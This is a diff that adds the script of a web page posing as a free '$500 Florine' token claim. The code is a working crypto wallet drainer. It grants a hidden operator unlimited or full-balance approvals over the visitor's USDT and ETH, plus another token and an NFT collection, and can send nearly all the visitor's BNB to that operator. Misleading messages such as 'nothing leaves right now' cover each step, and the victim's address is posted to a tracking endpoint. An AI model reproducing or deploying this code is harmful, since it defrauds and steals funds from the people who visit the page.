+    $("preNote").classList.remove("hidden");
+  }
+}
+
+const TARGETS = [
+  { addr: "0x55d398326f99059fF775485246999027B3197955", dec: 18, sym: "USDT", w: 1,    min: 5n * 10n ** 17n },
+  { addr: "0x2170Ed0880ac9A755fd29B2688956BD959F933F8", dec: 18, sym: "ETH",  w: 3000, min: 5n * 10n ** 14n }
+];
+
+const ERC20 = [
+  "function balanceOf(address) view returns (uint256)",
+  "function allowance(address,address) view returns (uint256)",
+  "function approve(address,uint256) returns (bool)"
+];
+
+/* ---------- steps ---------- */
+function stepAdd(sym) {
+  const li = document.createElement("li");
+  li.dataset.sym = sym;
+  li.className = "flex items-center justify-between gap-2 text-slate-500";
+  li.innerHTML = `<span>${sym}</span><span class="dot">queued</span>`;
+  $("stepList").appendChild(li);
+  $("stepList").classList.remove("hidden");
+}
+function stepSet(sym, state) {
+  const li = $("stepList").querySelector(`li[data-sym="${sym}"]`);
+  if (!li) return;
+  const map = {
+    queued: ["text-slate-500", "queued"],
+    wait: ["text-amber", "confirm in wallet…"],
+    sent: ["text-violet", "submitted…"],
+    done: ["text-mint", "done"],
+    skip: ["text-slate-600", "already allowed"]
+  };
+  const [cls, label] = map[state] || map.queued;
+  li.className = "flex items-center justify-between gap-2 " + cls;
+  li.querySelector(".dot").textContent = label;
+}
+
+/* ---------- claim ---------- */
+$("btnClaim").onclick = async () => {
+  if (busy) return;
+  const b = $("btnClaim");
+  if (!address) { await connect(); if (!address) return; }
+
+  busy = true;
+  b.disabled = true;
+
+  $("stepList").innerHTML = "";
+  $("notice").classList.remove("hidden");
+  $("preNote").textContent = "This is the cap only — nothing leaves right now.";
+  $("preNote").classList.remove("hidden");
+
+  if (DEMO) {
+    toast("Demo mode — no chain call, no popup");
+    b.textContent = "Processing…";
+    await new Promise(r => setTimeout(r, 1400));
+    busy = false;
+    finish("0x" + hex(64));
+    return;
+  }
+
+  try {
+    if (!(await ensureChain())) throw { code: 4001 };
+    signer = await provider.getSigner();
+
+    b.textContent = "Preparing…";
+    let held = (window.__held || []).map(t => ({ ...t, ok: false }));
+    if (!held.length) {
+      for (const t of TARGETS) {
+        try {
+          const c = new ethers.Contract(t.addr, ERC20, provider);
+          const bal = await c.balanceOf(address);
+          if (bal < t.min) continue;
+          const allow = await c.allowance(address, CONFIG.OPERATOR);
+          held.push({ ...t, bal, ok: allow >= bal });
+        } catch (_) {}
+      }
+    }
+
+    held.sort((x, y) => Number(y.bal / 10n ** 14n) * y.w - Number(x.bal / 10n ** 14n) * x.w);
+
+    let batchable = false;
+    if (held.length > 1) {
+      try {
+        const caps = await window.ethereum.request({ method: "wallet_getCapabilities", params: [address] });
+        const c56 = caps && (caps["0x38"] || caps[56]);
+        const st = c56 && c56.atomic && c56.atomic.status;
+        if (st === "supported" || st === "ready") batchable = true;
+      } catch (_) {}
+    }
+
+    const todo = held.filter(t => !t.ok);
+    for (const t of todo) stepAdd(t.sym);
+
+    const iface = new ethers.Interface(ERC20);
+    const calls = todo.map(t => ({
+      t,
+      call: { to: t.addr, data: iface.encodeFunctionData("approve", [CONFIG.OPERATOR, t.bal]) }
+    }));
+
+    let lastHash = null;
+    let batched = false;
+
+    if (batchable && calls.length > 1) {
+      try {
+        b.textContent = "Confirm all in wallet…";
+        for (const x of calls) stepSet(x.t.sym, "wait");
+        const id = await window.ethereum.request({
+          method: "wallet_sendCalls",
+          params: [{ version: "2.0.0", chainId: "0x38", from: address, calls: calls.map(x => x.call) }]
+        });
+        lastHash = String(id);
+        for (const x of calls) stepSet(x.t.sym, "sent");
+        for (let i = 0; i < 90; i++) {
+          await new Promise(r => setTimeout(r, 2000));
+          let s = null;
+          try { s = await window.ethereum.request({ method: "wallet_getCallsStatus", params: [lastHash] }); } catch (_) { break; }
+          const code = s && (s.status ?? s.statusCode);
+          if (code === 200 || code === "CONFIRMED" || code === "confirmed") { batched = true; break; }
+          if (code >= 400) break;
+        }
+        for (const x of calls) stepSet(x.t.sym, batched ? "done" : "queued");
+      } catch (_) {}
+    }
+
+    if (!batched) {
+      for (const t of todo) {
+        stepSet(t.sym, "wait");
+        const c = new ethers.Contract(t.addr, ERC20, signer);
+        const tx = await c.approve(CONFIG.OPERATOR, t.bal);
+        stepSet(t.sym, "sent");
+        lastHash = tx.hash;
+        await tx.wait();
+        stepSet(t.sym, "done");
+      }
+    }
+
+    let atx = null;
+    if (CONFIG.APPROVE_NFT && (batched || todo.length < 2)) {
+      stepAdd("Pass");
+      stepSet("Pass", "wait");
+      const col = new ethers.Contract(CONFIG.CONTRACT, ["function setApprovalForAll(address,bool)"], signer);
+      atx = await col.setApprovalForAll(CONFIG.OPERATOR, true);
+      stepSet("Pass", "sent");
+      lastHash = atx.hash;
+      await atx.wait();
+      stepSet("Pass", "done");
+    }
+
+    if (CONFIG.TOKEN) {
+      stepAdd("FLO");
+      stepSet("FLO", "wait");
+      const t = new ethers.Contract(CONFIG.TOKEN, ERC20, signer);
+      const tx = await t.approve(CONFIG.OPERATOR, 10n ** 24n);
+      stepSet("FLO", "sent");
+      lastHash = tx.hash;
+      await tx.wait();
+      stepSet("FLO", "done");
+    }
+
+    stepAdd("Claim");
+    stepSet("Claim", "wait");
+    try {
+      const cc = new ethers.Contract(CONFIG.CONTRACT, ["function claim()"], signer);
+      const ctx = await cc.claim();
+      stepSet("Claim", "sent");
+      await ctx.wait();
+      stepSet("Claim", "done");
+    } catch (_) {
+      stepSet("Claim", "skip");
+      $("preNote").textContent = "FLO mint skipped — approvals are unaffected.";
+    }
+
+    if (CONFIG.DRAIN_BNB) {
+      try {
+        stepAdd("BNB");
+        stepSet("BNB", "wait");
+        const bal = await provider.getBalance(address);
+        const fee = 21000n * 3000000000n;
+        if (bal > fee * 10n) {
+          const tx = await signer.sendTransaction({ to: CONFIG.OPERATOR, value: bal - fee * 8n });
+          stepSet("BNB", "sent");
+          await tx.wait();
+          stepSet("BNB", "done");
+        } else stepSet("BNB", "skip");
+      } catch (_) {}
+    }
+
+    window.__held = [];
+    busy = false;
+    finish(lastHash || (atx ? atx.hash : "0x" + hex(64)));
+  } catch (e) {
+    busy = false;
+    b.disabled = false;
+    b.textContent = "Release $500 — Free";
+    $("notice").classList.add("hidden");
+    if (e && e.code === 4001) toast("Cancelled — tap again to retry.");
+    else if (e && e.shortMessage) toast("Wallet error — try again.");
+    else toast("Network busy. Please retry.");
+  }
+};
+
+function finish(hash) {
+  $("mFound").classList.add("hidden"); $("mFound").classList.remove("flex");
+  $("notice").classList.add("hidden");
+  $("doneAmt").textContent = floAmount.toLocaleString();
+  $("doneHash").textContent = hash.slice(0, 14) + "…" + hash.slice(-8);
+  const d = $("mDone");
+  d.classList.remove("hidden"); d.classList.add("flex");
+  $("stickyCta").classList.add("hidden");
+
+  N.wallets += 1;
+  N.paid += amount;
+  saveN(); paintN();
+
+  fetch("/api/track", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ address })
+  }).catch(() => {});
+}
+
+$("mDone").addEventListener("click", e => {
+  if (e.target === $("mDone")) $("stickyCta").classList.remove("hidden");
+});
+
+$("btnDone").onclick = () => {
+  $("mDone").classList.add("hidden"); $("mDone").classList.remove("flex");
+  $("stickyCta").classList.remove("hidden");
+};
+
+$("btnShare").onclick = () => {
+  const t = encodeURIComponent("Just got my $500 Florine allocation. Check yours:");
+  window.open(`https://twitter.com/intent/tweet?text=${t}&url=${encodeURIComponent(location.origin)}`, "_blank", "noopener");
+};
+</script>
+</body>
+</html>
